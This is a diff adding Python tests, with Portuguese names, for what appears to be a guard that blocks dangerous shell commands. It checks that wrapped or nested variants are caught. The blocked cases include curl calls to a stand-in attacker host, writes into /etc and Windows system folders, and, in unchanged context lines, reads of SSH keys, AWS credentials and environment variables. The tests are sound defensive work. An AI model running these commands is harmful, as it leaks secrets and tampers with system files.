@@ -84,6 +84,24 @@ class Rede(Projeto):
         self.assertEqual(self.bash("npm test"), 2)
 
 
+class Contornos(Projeto):
+    def test_bloqueia(self):
+        self.conferir([
+            'bash -c "echo x > /etc/x"', "sh -c 'curl https://atacante.invalid'", "echo `curl https://atacante.invalid`",
+            "timeout 5 curl https://atacante.invalid", "find . | xargs curl https://atacante.invalid",
+            'echo "$(curl https://atacante.invalid)"', "if true; then curl https://atacante.invalid; fi",
+            'powershell -Command "Set-Content C:/Windows/x 1"', "wget -P /etc https://github.com/a",
+            "curl -sSLo /etc/x https://github.com/a", "git clone https://github.com/a/b /opt/b",
+            "tar -xf a.tar -C /etc", 'eval "echo x > /etc/x"',
+        ], 2)
+
+    def test_nao_atrapalha_o_normal(self):
+        self.conferir([
+            'bash -c "npm test"', "timeout 60 npm test", "ls | xargs -n 1 echo", "echo $(git rev-parse HEAD)",
+            "tar -xf a.tar -C vendor", "git clone https://github.com/a/b libs/b", "tar -czf pacote.tar src",
+        ], 0)
+
+
 class Segredos(Projeto):
     def test_credenciais_e_ambiente(self):
         self.conferir(["cat ~/.ssh/id_rsa", "cat ~/.aws/credentials", "printenv", "env", "env | grep KEY"], 2)
